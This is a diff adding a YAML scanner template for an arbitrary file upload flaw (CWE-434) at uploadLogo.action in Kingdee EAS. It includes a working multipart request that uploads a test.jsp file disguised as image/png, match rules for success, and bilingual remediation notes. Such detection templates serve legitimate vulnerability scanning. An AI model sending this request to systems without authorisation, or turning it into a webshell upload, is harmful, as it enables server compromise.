@@ -1,0 +1,104 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0441
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /plt_portal/setting/uploadLogo.action
+    Headers: "X-Forwarded-For: \nContent-Type: multipart/form-data; boundary=04844569c7ca7d21a3ca115dca477d62"
+    PostData: |-
+      --04844569c7ca7d21a3ca115dca477d62
+      Content-Disposition: form-data; name="chooseLanguage_top"; filename="chooseLanguage_top"
+
+      ch
+      --04844569c7ca7d21a3ca115dca477d62
+      Content-Disposition: form-data; name="dataCenter"; filename="dataCenter"
+
+      xx
+      --04844569c7ca7d21a3ca115dca477d62
+      Content-Disposition: form-data; name="insId"; filename="insId"
+
+
+      --04844569c7ca7d21a3ca115dca477d62
+      Content-Disposition: form-data; name="type"; filename="type"
+
+      top
+      --04844569c7ca7d21a3ca115dca477d62
+      Content-Disposition: form-data; name="upload"; filename="test.jsp"
+      Content-Type: image/png
+
+      test
+      --04844569c7ca7d21a3ca115dca477d62--
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: ""
+    Condition: contains_any
+    Content: |-
+      200
+      201
+      202
+      204
+      302
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: chooseLanguage_top
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 45
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "8.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金蝶OA-EAS系统 uploadLogo.action 任意文件上传漏洞
+    Description: |-
+      金蝶 EAS 及 EAS Cloud 是金蝶软件公司推出的一套企业级应用软件套件，旨在帮助企业实现全面的管理和业务流程优化。金蝶 EAS 及 EAS Cloud 在 uploadLogo.action 存在文件上传漏洞，攻击者可以利用文件上传漏洞执行恶意代码、写入后门、读取敏感文件，从而可能导致服务器受到攻击并被控制。
+      上传请求里带的文件名是 `chooseLanguage_top`，**且**返回成功状态、响应体回显该文件名 → 判定服务端接受了这次上传（多数上传接口成功时返回文件路径/URL，其中含文件名）。
+      本模版只证明「文件被接受」，**不等于可执行**——要证明 getshell 需要再访问上传后的路径（第二步），而语料里没有给出该路径，故未生成；若目标把请求体原样回显（表单回显页），会误报，请人工复核。
+    Solution: 上传接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；上传文件重命名（不保留用户文件名）、存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给 PHP）。
+    AffectedProducts: 指纹：app="Kingdee-EAS"
+  en:
+    Name: Arbitrary File Upload Vulnerability via uploadLogo.action in Kingdee OA-EAS
+    Description: |-
+      Kingdee EAS and EAS Cloud are an enterprise application software suite launched by Kingdee Software, designed to help enterprises achieve comprehensive management and business process optimization. Kingdee EAS and EAS Cloud have a file upload vulnerability in uploadLogo.action; attackers can exploit the file upload vulnerability to execute malicious code, write backdoors, and read sensitive files, potentially leading to the server being attacked and taken over.
+      The file name carried in the upload request is `chooseLanguage_top`, **and** the request returns a success status and the response body echoes that file name → the server is judged to have accepted this upload (most upload endpoints return a file path/URL containing the file name on success).
+      This template only proves that "the file was accepted", which **does not mean it is executable** — proving getshell requires additionally visiting the uploaded path (step two), which the corpus does not provide, so it was not generated; if the target echoes the request body verbatim (form echo page), it will cause a false positive, please review manually.
+    Solution: Upload endpoints must require authentication and perform dual validation of extension whitelist plus Content-Type; rename uploaded files (do not keep the user-supplied file name) and store them outside the web root; disable script parsing in upload directories (e.g. an Nginx `location ^~ /uploads { }` block that does not forward requests to PHP).
+    AffectedProducts: 'Fingerprint: app="Kingdee-EAS"'
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
